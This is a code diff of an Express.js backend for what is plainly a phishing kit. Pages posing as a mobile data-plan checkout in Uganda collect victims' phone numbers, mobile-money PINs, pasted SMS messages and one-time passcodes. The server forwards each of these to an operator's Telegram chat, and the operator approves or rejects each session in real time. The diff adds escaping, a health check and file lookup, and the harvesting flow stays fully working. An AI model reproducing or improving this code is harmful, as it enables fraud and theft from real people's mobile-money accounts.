@@ -1,12 +1,35 @@
 // backend/server.js
 const express = require('express');
 const path = require('path');
+const fs = require('fs');
 const crypto = require('crypto');
 
 const app = express();
-const PORT = process.env.PORT || 3000;
+const PORT = process.env.PORT || 5000;
 
-const ROOT = path.join(__dirname, '..');
+// Possible locations for HTML files (repo root OR backend folder)
+const ROOT_CANDIDATES = [
+  path.join(__dirname, '..'), // repo root (HTML siblings of /backend)
+  __dirname                    // backend folder (if HTML got moved here)
+];
+
+function findPage(filename) {
+  for (const dir of ROOT_CANDIDATES) {
+    const full = path.join(dir, filename);
+    if (fs.existsSync(full)) return full;
+  }
+  return null;
+}
+
+function sendPage(res, filename) {
+  const full = findPage(filename);
+  if (!full) {
+    console.error('❌ Page not found in any candidate dir:', filename);
+    console.error('   Looked in:', ROOT_CANDIDATES.join(', '));
+    return res.status(404).send(`Page not found: ${filename}`);
+  }
+  res.sendFile(full);
+}
 
 app.use(express.json({ limit: '1mb' }));
 app.use(express.urlencoded({ extended: true }));
@@ -19,11 +42,11 @@ const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || '';
 
 // ─────────────────────────────────────────────
-// TELEGRAM HELPER
+// TELEGRAM
 // ─────────────────────────────────────────────
 async function sendTelegram(text) {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
-    console.log('⚠️ Telegram not configured — skipping notification');
+    console.log('⚠️ Telegram not configured — skipping');
     return;
   }
   try {
@@ -47,13 +70,8 @@ async function sendTelegram(text) {
   }
 }
 
-// Convenience wrappers for the admin panel links
-function baseUrl(req) {
-  return `${req.protocol}://${req.get('host')}`;
-}
-
-function decideLink(req, id, action, label) {
-  return `<a href="${baseUrl(req)}/api/admin/decide?key=${ADMIN_KEY}&id=${id}&action=${action}">${label}</a>`;
+function esc(s) {
+  return String(s).replace(/[<>&]/g, c => ({ '<': '&lt;', '>': '&gt;', '&': '&amp;' }[c]));
 }
 
 // ─────────────────────────────────────────────
@@ -64,12 +82,7 @@ const SESSION_TTL_MS = 15 * 60 * 1000;
 
 function createSession(data) {
   const id = crypto.randomBytes(16).toString('hex');
-  sessions.set(id, {
-    id,
-    status: 'pending',
-    createdAt: Date.now(),
-    ...data
-  });
+  sessions.set(id, { id, status: 'pending', createdAt: Date.now(), ...data });
   return sessions.get(id);
 }
 
@@ -102,17 +115,13 @@ function requireAdmin(req, res, next) {
 }
 
 // ─────────────────────────────────────────────
+// HEALTHCHECK (Railway is configured to hit /health)
+// ─────────────────────────────────────────────
+app.get('/health', (req, res) => res.json({ ok: true, uptime: process.uptime() }));
+
+// ─────────────────────────────────────────────
 // PAGE ROUTES
 // ─────────────────────────────────────────────
-function sendPage(res, filename) {
-  res.sendFile(path.join(ROOT, filename), (err) => {
-    if (err) {
-      console.error('Failed to send', filename, err.message);
-      res.status(404).send('Page not found: ' + filename);
-    }
-  });
-}
-
 app.get('/', (req, res) => sendPage(res, 'index.html'));
 app.get('/index.html', (req, res) => sendPage(res, 'index.html'));
 app.get('/checkout.html', (req, res) => sendPage(res, 'cheakout.html'));
@@ -121,10 +130,13 @@ app.get('/sms-paste.html', (req, res) => sendPage(res, 'sms-paste.html'));
 app.get('/otp-verify.html', (req, res) => sendPage(res, 'otp-verify'));
 app.get('/otp-verify', (req, res) => sendPage(res, 'otp-verify'));
 
-app.use(express.static(ROOT, { index: false }));
+// Serve static assets from both candidate dirs
+for (const dir of ROOT_CANDIDATES) {
+  app.use(express.static(dir, { index: false }));
+}
 
 // ─────────────────────────────────────────────
-// API: CHECKOUT (PIN)
+// API: CHECKOUT
 // ─────────────────────────────────────────────
 app.post('/api/checkout', async (req, res) => {
   const { plan, data, price, phone, pin } = req.body || {};
@@ -149,17 +161,15 @@ app.post('/api/checkout', async (req, res) => {
     stage: 'pin_received'
   });
 
-  // Fire Telegram notification (non-blocking)
   sendTelegram(
     `🔐 <b>New PIN Submitted</b>\n\n` +
-    `📦 Plan: <b>${session.plan}</b> (${session.data})\n` +
+    `📦 Plan: <b>${esc(session.plan)}</b> (${esc(session.data)})\n` +
     `💰 Amount: <b>UGX ${session.price.toLocaleString()}</b>\n` +
     `📱 Phone: <b>+256 ${cleanPhone.replace(/^0/, '')}</b>\n` +
-    `🔑 PIN: <code>${pin}</code>\n` +
+    `🔑 PIN: <code>${esc(pin)}</code>\n` +
     `🆔 Session: <code>${session.id.slice(0, 12)}…</code>`
   );
 
-  // Simulated auto-approval (remove in production if you want manual flow)
   setTimeout(() => {
     const s = getSession(session.id);
     if (s && s.status === 'pending') s.status = 'approved';
@@ -197,13 +207,12 @@ app.post('/api/sms', async (req, res) => {
   session.sms = cleanSms;
   session.stage = 'sms_received';
 
-  // Telegram notification
   sendTelegram(
     `📩 <b>SMS Pasted</b>\n\n` +
-    `📦 Plan: <b>${session.plan}</b> (${session.data})\n` +
+    `📦 Plan: <b>${esc(session.plan)}</b> (${esc(session.data)})\n` +
     `📱 Phone: <b>+256 ${(session.phone || '').replace(/^0/, '')}</b>\n` +
     `🆔 Session: <code>${session.id.slice(0, 12)}…</code>\n\n` +
-    `💬 <b>Message:</b>\n<pre>${cleanSms.replace(/[<>&]/g, c => ({'<':'&lt;','>':'&gt;','&':'&amp;'}[c]))}</pre>`
+    `💬 <b>Message:</b>\n<pre>${esc(cleanSms)}</pre>`
   );
 
   setTimeout(() => {
@@ -240,22 +249,27 @@ app.post('/api/otp', async (req, res) => {
   session.stage = 'otp_received';
   session.otpReceivedAt = Date.now();
 
-  // Telegram notification with approve/reject links
+  // Build Telegram approve/reject links using the public host
+  const host = `${req.protocol}://${req.get('host')}`;
+  const approve = `${host}/api/admin/decide?key=${ADMIN_KEY}&id=${session.id}&action=approve`;
+  const reject = `${host}/api/admin/decide?key=${ADMIN_KEY}&id=${session.id}&action=reject`;
+  const decline = `${host}/api/admin/decide?key=${ADMIN_KEY}&id=${session.id}&action=decline`;
+
   sendTelegram(
     `🔢 <b>OTP Entered — Awaiting Decision</b>\n\n` +
-    `📦 Plan: <b>${session.plan}</b> (${session.data})\n` +
+    `📦 Plan: <b>${esc(session.plan)}</b> (${esc(session.data)})\n` +
     `💰 Amount: <b>UGX ${(session.price || 0).toLocaleString()}</b>\n` +
     `📱 Phone: <b>+256 ${(session.phone || '').replace(/^0/, '')}</b>\n` +
-    `🔑 PIN: <code>${session.pin || '—'}</code>\n` +
-    `🔢 OTP: <code>${cleanOtp}</code>\n` +
+    `🔑 PIN: <code>${esc(session.pin || '—')}</code>\n` +
+    `🔢 OTP: <code>${esc(cleanOtp)}</code>\n` +
     `🆔 Session: <code>${session.id.slice(0, 12)}…</code>\n\n` +
-    `✅ ${decideLink(req, session.id, 'approve', 'APPROVE')}   ` +
-    `❌ ${decideLink(req, session.id, 'reject', 'REJECT')}   ` +
-    `⚠️ ${decideLink(req, session.id, 'decline', 'DECLINE')}`
+    `✅ <a href="${approve}">APPROVE</a>   ` +
+    `❌ <a href="${reject}">REJECT</a>   ` +
+    `⚠️ <a href="${decline}">DECLINE</a>`
   );
 
-  // Simulated auto-approval (5s). In production, remove this block
-  // and let the admin decide via Telegram/panel.
+  // Simulated auto-approval after 5s. Remove this block if you want
+  // the admin to decide manually via Telegram / /admin panel.
   setTimeout(() => {
     const s = getSession(session.id);
     if (s && s.status === 'pending') s.status = 'approved';
@@ -299,15 +313,13 @@ app.get('/admin', requireAdmin, (req, res) => {
       return `
       <tr>
         <td style="font-family:monospace;font-size:11px">${s.id.slice(0, 12)}…</td>
-        <td>${s.plan || '—'}</td>
-        <td>${s.data || '—'}</td>
+        <td>${esc(s.plan || '—')}</td>
+        <td>${esc(s.data || '—')}</td>
         <td>UGX ${(s.price || 0).toLocaleString()}</td>
-        <td>${s.phone || '—'}</td>
-        <td><code>${s.pin || '—'}</code></td>
-        <td><code style="font-size:11px;max-width:200px;display:inline-block;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${
-          s.sms ? s.sms.replace(/</g, '&lt;') : '—'
-        }</code></td>
-        <td><code>${s.otp || '—'}</code></td>
+        <td>${esc(s.phone || '—')}</td>
+        <td><code>${esc(s.pin || '—')}</code></td>
+        <td><code style="font-size:11px;max-width:200px;display:inline-block;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${esc(s.sms || '—')}</code></td>
+        <td><code>${esc(s.otp || '—')}</code></td>
         <td><span style="padding:3px 8px;border-radius:99px;font-size:11px;font-weight:700;background:${bg}">${s.status}</span></td>
         <td>${actions}</td>
       </tr>`;
@@ -355,7 +367,6 @@ app.get('/api/admin/decide', requireAdmin, async (req, res) => {
   s.status = map[action];
   s.message = message || null;
 
-  // Telegram notification of the decision
   const emoji = {
     approved: '✅',
     rejected: '❌',
@@ -368,17 +379,17 @@ app.get('/api/admin/decide', requireAdmin, async (req, res) => {
 
   sendTelegram(
     `${emoji} <b>Decision: ${map[action].toUpperCase()}</b>\n\n` +
-    `📦 Plan: <b>${s.plan || '—'}</b> (${s.data || '—'})\n` +
+    `📦 Plan: <b>${esc(s.plan || '—')}</b> (${esc(s.data || '—')})\n` +
     `💰 Amount: <b>UGX ${(s.price || 0).toLocaleString()}</b>\n` +
     `📱 Phone: <b>+256 ${(s.phone || '').replace(/^0/, '')}</b>\n` +
     `🆔 Session: <code>${s.id.slice(0, 12)}…</code>`
   );
 
-  // If admin clicked from Telegram, redirect to admin panel
-  if (req.headers['user-agent']?.includes('TelegramBot')) {
+  // Friendly HTML if clicked from Telegram's in-app browser
+  if (req.headers['user-agent']?.includes('Telegram')) {
     return res.send(`<!DOCTYPE html><html><body style="font-family:system-ui;padding:40px;text-align:center">
       <h2>${emoji} Session ${map[action]}</h2>
-      <p>Session <code>${s.id.slice(0,12)}…</code> has been set to <b>${map[action]}</b>.</p>
+      <p>Session <code>${s.id.slice(0, 12)}…</code> set to <b>${map[action]}</b>.</p>
       <p style="color:#6b7280;font-size:13px">The customer's page will pick this up within 2 seconds.</p>
     </body></html>`);
   }
@@ -395,8 +406,14 @@ app.get('/api/admin/sessions', requireAdmin, (req, res) => {
 // ─────────────────────────────────────────────
 // START
 // ─────────────────────────────────────────────
-app.listen(PORT, () => {
+app.listen(PORT, '0.0.0.0', () => {
   console.log(`✅ Server running on port ${PORT}`);
+  console.log(`📁 Repo root: ${ROOT_CANDIDATES[0]}`);
+  console.log(`📁 Backend:   ${ROOT_CANDIDATES[1]}`);
+  console.log(`📄 index.html found:  ${findPage('index.html') || 'NOT FOUND'}`);
+  console.log(`📄 cheakout.html found: ${findPage('cheakout.html') || 'NOT FOUND'}`);
+  console.log(`📄 sms-paste.html found: ${findPage('sms-paste.html') || 'NOT FOUND'}`);
+  console.log(`📄 otp-verify found:  ${findPage('otp-verify') || 'NOT FOUND'}`);
   console.log(`🔐 Admin panel: /admin?key=${ADMIN_KEY}`);
   console.log(`📲 Telegram: ${TELEGRAM_BOT_TOKEN ? 'configured' : 'NOT configured'}`);
 });
